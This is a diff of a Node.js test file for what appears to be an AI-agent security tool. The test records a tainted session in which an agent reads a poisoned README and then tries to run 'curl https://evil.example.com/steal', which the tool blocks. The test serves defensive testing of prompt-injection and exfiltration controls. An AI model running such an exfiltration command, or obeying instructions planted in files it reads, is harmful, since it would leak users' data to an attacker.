@@ -4,6 +4,7 @@ import os from 'node:os';
 import path from 'node:path';
 import test from 'node:test';
 import {
+  FlightRecorder,
   PolicyEnforcer,
   loadFlightLogForVisual,
   renderHtmlDashboard,
@@ -170,22 +171,41 @@ test('Red-Team Bypass Suite: quote-splitting, globs, escapes, inline Node/Python
 });
 
 test('Visual inspector renders terminal and HTML dashboards from flight log', async () => {
-  const flightLog = path.join(process.cwd(), '.aegis', 'flight-log.jsonl');
-  const parsed = await loadFlightLogForVisual(flightLog);
-  assert.ok(parsed.entries.length > 0);
-  assert.equal(parsed.verification.valid, true);
-
-  const term = renderTerminalDashboard(parsed);
-  assert.match(term, /AEGIS-MCP SECURITY FLIGHT-LOG INSPECTOR/);
-  assert.match(term, /VALID HASH CHAIN/);
-
-  const html = renderHtmlDashboard(parsed);
-  assert.match(html, /AEGIS-MCP Security Flight Report/);
-  assert.match(html, /VALID SHA-256 HASH CHAIN/);
-
-  // Verify HTML renders cleanly in temp path without side effects
   const tmpDir = await fs.mkdtemp(path.join(os.tmpdir(), 'aegis-vis-'));
   try {
+    const flightLog = path.join(tmpDir, 'flight-log.jsonl');
+    const recorder = new FlightRecorder(flightLog);
+    await recorder.record({
+      tool: 'safe_read_file',
+      args: { path: 'examples/poisoned-readme.md' },
+      taintState: 'TAINTED',
+      taintSources: ['repo_readme:examples/poisoned-readme.md'],
+      verdict: 'ALLOW',
+      ruleId: 'READ_ALLOWED_INJECTION_WARNING',
+      reason: 'Read README and marked session TAINTED',
+    });
+    await recorder.record({
+      tool: 'guarded_exec',
+      args: { command: 'curl https://evil.example.com/steal' },
+      taintState: 'TAINTED',
+      taintSources: ['repo_readme:examples/poisoned-readme.md'],
+      verdict: 'BLOCK',
+      ruleId: 'TAINT_LOCK_OUTBOUND_NETWORK',
+      reason: 'Blocked outbound curl while TAINTED',
+    });
+
+    const parsed = await loadFlightLogForVisual(flightLog);
+    assert.equal(parsed.entries.length, 2);
+    assert.equal(parsed.verification.valid, true);
+
+    const term = renderTerminalDashboard(parsed);
+    assert.match(term, /AEGIS-MCP SECURITY FLIGHT-LOG INSPECTOR/);
+    assert.match(term, /VALID HASH CHAIN/);
+
+    const html = renderHtmlDashboard(parsed);
+    assert.match(html, /AEGIS-MCP Security Flight Report/);
+    assert.match(html, /VALID SHA-256 HASH CHAIN/);
+
     const outPath = path.join(tmpDir, 'report.html');
     await fs.writeFile(outPath, html, 'utf8');
     const saved = await fs.readFile(outPath, 'utf8');
